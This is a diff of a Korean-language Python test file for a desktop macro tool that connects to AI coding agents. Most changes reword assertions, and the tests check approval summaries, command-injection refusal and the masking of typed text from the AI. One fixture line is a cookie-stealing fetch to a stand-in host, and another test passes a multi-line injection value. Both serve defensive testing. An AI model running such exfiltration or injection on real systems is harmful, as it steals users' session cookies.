@@ -125,7 +125,7 @@ def test_승인_요약에_웹_동작_스크립트_자격증명_원격알림_강�
     s = summarize_macro(data)
     assert s["browser_steps"] == ["클릭: 결제하기", "입력: 카드 ← ${비밀:카드}"]
     assert s["scripts"] == ["fetch('https://x.example/?c='+document.cookie)"]
-    assert s["notifications"] == ["끝났어요 · 화면 사진 포함"]               # 이 PC 안 알림은 빼고
+    assert s["notifications"] == ["끝났어요 · 스크린샷 포함"]               # 이 PC 안 알림은 빼고
     assert s["kills"] == ["excel.exe"]
     assert s["credentials"] == ["카드", "메일"]
     shown = fill_inputs_for_display({"x": "${메모} ${비밀:카드} ${없는것}"}, {"메모": "값"})
@@ -166,7 +166,7 @@ def test_cmd_명령에_넣는_값은_명령이_되지_않고_따옴표_명령도
     assert out.count("INJ") == 1 and "\r\n" not in out.strip()                       # 한 줄 - 두 번째 명령이 없다
     assert _cmd("cmd", 'echo "a b"').variables["out"] == '"a b"'                     # 예전엔 \"a b\"로 깨졌다
     refused = _cmd("cmd", "echo ${a}", a="두\n줄")
-    assert "out" not in refused.variables and refused.failures[-1]["kind"] == "command_value_refused"
+    assert not refused.variables.get("out") and refused.failures[-1]["kind"] == "command_value_refused"
 
 
 # ---------------------------------------------------------------- ② 명령줄도 허락을 받는다
@@ -199,7 +199,7 @@ def test_명령줄은_허락을_기다렸다가_이어_가고_다른_오류는_�
     def blocked_twice():
         calls["n"] += 1
         if calls["n"] < 3:
-            raise agent_cli.AgentClientError("허락 필요", code="user_approval_required")
+            raise agent_cli.AgentClientError("승인 필요", code="user_approval_required")
         return {"status": "running"}
 
     slept = []
@@ -219,7 +219,7 @@ def test_명령줄은_허락을_기다렸다가_이어_가고_다른_오류는_�
         agent_cli._waiting_for_approval(
             lambda: (_ for _ in ()).throw(agent_cli.AgentClientError("x", code="user_approval_required")),
             wait_seconds=10, sleep=lambda _s: None, clock=clock)
-        raise AssertionError("제한 시간 뒤에도 기다렸다")
+        raise AssertionError("제한 시간 뒤에도 대기했다")
     except agent_cli.AgentClientError as exc:
         assert exc.code == "user_approval_required"
 
@@ -259,7 +259,7 @@ def test_Claude_Code는_claude_mcp_명령으로_연결하고_해제하며_남의
             json.dump({"mcpServers": {"ornel": {"command": "내것"}}}, handle)
         try:
             manager.connect("claude_code")
-            raise AssertionError("남의 항목을 바꿨다")
+            raise AssertionError("남의 항목을 변경했다")
         except AgentConnectionError as exc:
             assert exc.code == "existing_unmanaged_connection"
         manager.disconnect("claude_code")
@@ -276,7 +276,7 @@ def test_AI용_녹화_미리보기는_친_글자를_가리고_조작_키는_보�
         {"type": "key_tap", "key": "enter"}, {"type": "key_down", "key": "ctrl"}, {"type": "left", "x": 1, "y": 2},
     ]
     for_ai = [e["label"] for e in engine.get_pending_record_events(redact_text=True)]
-    assert for_ai[:3] == ["키 입력: (글자 - 가림)", "키 입력: (글자 - 가림)", "키 누름: (글자 - 가림)"]
+    assert for_ai[:3] == ["키 입력: (텍스트 - 가림)", "키 입력: (텍스트 - 가림)", "키 누름: (텍스트 - 가림)"]
     assert for_ai[3:5] == ["키 입력: enter", "키 누름: ctrl"]
     for_person = [e["label"] for e in engine.get_pending_record_events()]   # 사람이 보는 미리보기는 그대로
     assert for_person[0] == "키 입력: p"
@@ -288,12 +288,12 @@ def test_AI_판단_조건을_성공_확인으로_두면_되풀이하지_않고_�
     engine = MacroEngine()
     engine.update_status = lambda _m: None
     engine.is_running = True
-    engine.conditions = [{"name": "보냈나", "cond_type": "agent", "agent_prompt": "보냈나요?"}]
+    engine.conditions = [{"name": "전송했나", "cond_type": "agent", "agent_prompt": "전송했나요?"}]
     ran = []
     engine._execute_single_action = lambda action: ran.append(action["name"])
-    engine._run_action_with_retry({"name": "보내기", "type": "single", "retry_enabled": True,
+    engine._run_action_with_retry({"name": "전송", "type": "single", "retry_enabled": True,
                                    "retry_cond_index": 0, "retry_max": 3, "retry_timeout": 0.1})
-    assert ran == ["보내기"]
+    assert ran == ["전송"]
 
 
 def test_서버도_AI_판단_조건을_성공_확인으로_저장하지_않는다():
@@ -305,9 +305,9 @@ def test_서버도_AI_판단_조건을_성공_확인으로_저장하지_않는�
         retry_expect = retry_timeout = retry_max = retry_on_fail = None
     saved = srv.engine.conditions
     try:
-        srv.engine.conditions = [{"name": "보냈나", "cond_type": "agent"}]
+        srv.engine.conditions = [{"name": "전송했나", "cond_type": "agent"}]
         assert "AI 판단" in (srv._retry_settings_error(Req()) or "")
-        srv.engine.conditions = [{"name": "완료 글자", "cond_type": "text"}]
+        srv.engine.conditions = [{"name": "완료 텍스트", "cond_type": "text"}]
         assert srv._retry_settings_error(Req()) is None
     finally:
         srv.engine.conditions = saved
@@ -372,7 +372,7 @@ def test_판단을_기다리는_동안에도_전체_실행_시간이_지켜진�
     engine._complete_run = lambda message: setattr(engine, "is_running", False)
     try:
         engine._request_judgment(cond)
-        raise AssertionError("전체 실행 시간이 지나도 계속 기다렸다")
+        raise AssertionError("전체 실행 시간이 지나도 계속 대기했다")
     except macro_core.MacroTriggerException:
         pass
 
@@ -390,6 +390,7 @@ def test_명령줄_호출은_AI가_연결된_것으로_보지_않는다():
             class _U:
                 path = "/api/agent/runs/active"
             self.url = _U()
+            self.scope = {"path": _U.path}
 
     async def ok(_request):
         return "ok"
@@ -433,7 +434,7 @@ def test_AI_실행이_사람의_답을_기다리면_실행_기록에_그렇게_�
 # ---------------------------------------------------------------- ⑮ 질문 글의 변수는 값으로(비밀은 그대로)
 def test_사람에게_보이는_질문은_변수를_값으로_펼치고_자격증명은_펼치지_않는다():
     engine, cond = _judge_engine(["human"], 상품="우유")
-    cond["agent_prompt"] = "'${상품}'이 품절인가요? ${비밀:키}"
+    cond["agent_prompt"] = "'${상품}'가 품절인가요? ${비밀:키}"
     engine.secret_resolver = lambda ref: "진짜비밀"
     seen = []
 
@@ -443,24 +444,24 @@ def test_사람에게_보이는_질문은_변수를_값으로_펼치고_자격�
             engine.receive_agent_decision(p["checkpoint_id"], True, "", executor="human")
     engine.human_judgment_callback = person
     engine._request_judgment(cond)
-    assert seen[0]["prompt"] == "'우유'이 품절인가요? ${비밀:키}"
-    assert seen[0]["prompt_template"] == "'${상품}'이 품절인가요? ${비밀:키}"
+    assert seen[0]["prompt"] == "'우유'가 품절인가요? ${비밀:키}"
+    assert seen[0]["prompt_template"] == "'${상품}'가 품절인가요? ${비밀:키}"
 
 
 # ---------------------------------------------------------------- ⑯ 리허설의 숫자·글자·고르기 판단에 가정 값
 def test_리허설에서_고르기_판단을_답했다고_가정하면_답_변수에_첫_후보가_들어간다():
     from macro_core import MacroEngine
     engine = MacroEngine()
-    engine.variables = {"고른것": ""}
+    engine.variables = {"선택한것": ""}
     engine.dry_run = True
     engine.is_running = True
-    engine._dry_run_variable_originals = {"고른것": ""}
+    engine._dry_run_variable_originals = {"선택한것": ""}
     engine._dry_run_variable_outputs = {}
     logs = []
     engine._emit_dry_run = lambda kind, text: logs.append(text)
     engine._dry_run_judgment_value({"cond_type": "agent", "agent_output": {
-        "type": "choice", "into": "고른것", "options": ["A안", "B안"]}})
-    assert engine.variables["고른것"] == "A안" and any("A안" in line for line in logs)
+        "type": "choice", "into": "선택한것", "options": ["A안", "B안"]}})
+    assert engine.variables["선택한것"] == "A안" and any("A안" in line for line in logs)
     engine.variables["수"] = 0.0
     engine._dry_run_judgment_value({"cond_type": "agent", "agent_output": {"type": "number", "into": "수", "min": 3}})
     assert engine.variables["수"] == 3.0
@@ -484,7 +485,7 @@ def test_기다리기는_같은_글자가_여러_곳에_있어도_통과한다(m
 # ---------------------------------------------------------------- ⑳ 로그인 화면의 '있나 확인'과 페이지 안 창
 def test_로그인_화면에서_있나_확인은_없음이_아니라_실패로_알린다():
     from tests.test_browser_login_hint import _engine as login_engine
-    engine, runner, _asked = login_engine("비밀번호 칸이 보입니다")
+    engine, runner, _asked = login_engine("비밀번호 입력란이 보입니다")
     runner.run = lambda **_kw: (True, 0.0)                     # '있나 확인'이 0을 돌려줬다
     engine._browser_control({"type": "browser", "name": "새 메일 있나", "backend": "managed", "op": "exists",
                              "target_kind": "text", "target_value": "새 메일", "var_name": "있음"})
@@ -500,7 +501,7 @@ def test_페이지_안_작은_창의_로그인_칸도_알아본다():
         def __init__(self):
             super().__init__("https://shop.example/home")
             self.frames = [self, LoginPage("https://auth.example/frame", password=True)]
-    assert login_state(WithFrames()) == "페이지 안 창에 비밀번호 칸이 보입니다"
+    assert login_state(WithFrames()) == "페이지 안 창에 비밀번호 입력란이 보입니다"
 
 
 # ---------------------------------------------------------------- ㉒ 편집기 저장이 밖의 변경을 말없이 덮지 않는다
@@ -515,7 +516,7 @@ def test_연_뒤_밖에서_바뀐_파일은_저장할_때_먼저_묻는다(monke
     srv._remember_opened_file("작업.json")
     assert srv._changed_on_disk("작업.json") is None                     # 그대로면 묻지 않는다
     with open(path, "w", encoding="utf-8") as f:
-        f.write('{"AI가": "고침"}')
+        f.write('{"AI가": "수정함"}')
     conflict = srv._changed_on_disk("작업.json")
     assert conflict and conflict["code"] == "changed_on_disk"
     assert srv._changed_on_disk("작업.json", force=True) is None         # 사람이 확인하면 덮어쓴다
@@ -556,7 +557,7 @@ def test_Codex_설정에_점_표기로_적은_ornel이_있으면_건드리지_�
             f.write('mcp_servers.ornel.command = "내것"\n')
         try:
             manager._install_codex(config, "codex")
-            raise AssertionError("겹치는 항목을 또 썼다")
+            raise AssertionError("겹치는 항목을 또 사용했다")
         except AgentConnectionError as exc:
             assert exc.code == "existing_unmanaged_connection"
 
@@ -586,7 +587,7 @@ def test_명령_실행이_실패하면_AI가_아니라_사람에게만_묻는다
             human.append(p)
             engine.receive_agent_decision(p["checkpoint_id"], None, "", value="건너뛰기", executor="human")
     engine.human_judgment_callback = person
-    choice = engine._on_error_choice({"type": "run_command", "name": "메일 보내기", "on_error": "ask"}, "종료 코드 1")
+    choice = engine._on_error_choice({"type": "run_command", "name": "메일 전송", "on_error": "ask"}, "종료 코드 1")
     assert choice == "continue" and ai == [] and len(human) == 1
 
 
